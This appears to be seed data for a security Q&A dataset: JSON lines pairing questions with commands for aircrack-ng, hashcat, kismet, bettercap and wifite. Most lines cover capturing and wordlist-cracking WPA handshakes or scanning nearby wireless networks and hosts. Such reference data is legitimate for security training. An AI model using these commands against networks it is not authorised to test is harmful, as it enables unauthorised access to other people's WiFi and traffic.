+{"cmd": "aircrack-ng", "question": "crack a captured WPA handshake", "command": "aircrack-ng -w /usr/share/wordlists/rockyou.txt handshake-01.cap", "source": "secask-seed"}
+{"cmd": "aircrack-ng", "question": "crack a converted handshake with hashcat instead", "command": "hashcat -m 22000 capture.hc22000 /usr/share/wordlists/rockyou.txt", "source": "secask-seed"}
+{"cmd": "kismet", "question": "start kismet on a monitor-capable interface", "command": "sudo kismet -c wlan1", "source": "secask-seed"}
+{"cmd": "bettercap", "question": "scan wifi networks and clients", "command": "sudo bettercap -iface wlan0 -eval 'wifi.recon on'", "source": "secask-seed"}
+{"cmd": "bettercap", "question": "discover hosts on the local network", "command": "sudo bettercap -iface eth0 -eval 'net.probe on; sleep 10; net.show; quit'", "source": "secask-seed"}
+{"cmd": "bettercap", "question": "capture WPA handshakes of a channel", "command": "sudo bettercap -iface wlan0mon -eval 'wifi.recon.channel 6; wifi.recon on'", "source": "secask-seed"}
+{"cmd": "wifite", "question": "audit nearby WPA networks automatically", "command": "sudo wifite --wpa --kill", "source": "secask-seed"}
+{"cmd": "wifite", "question": "target one network by name", "command": "sudo wifite -e 'MyHomeWiFi' --dict /usr/share/wordlists/rockyou.txt", "source": "secask-seed"}
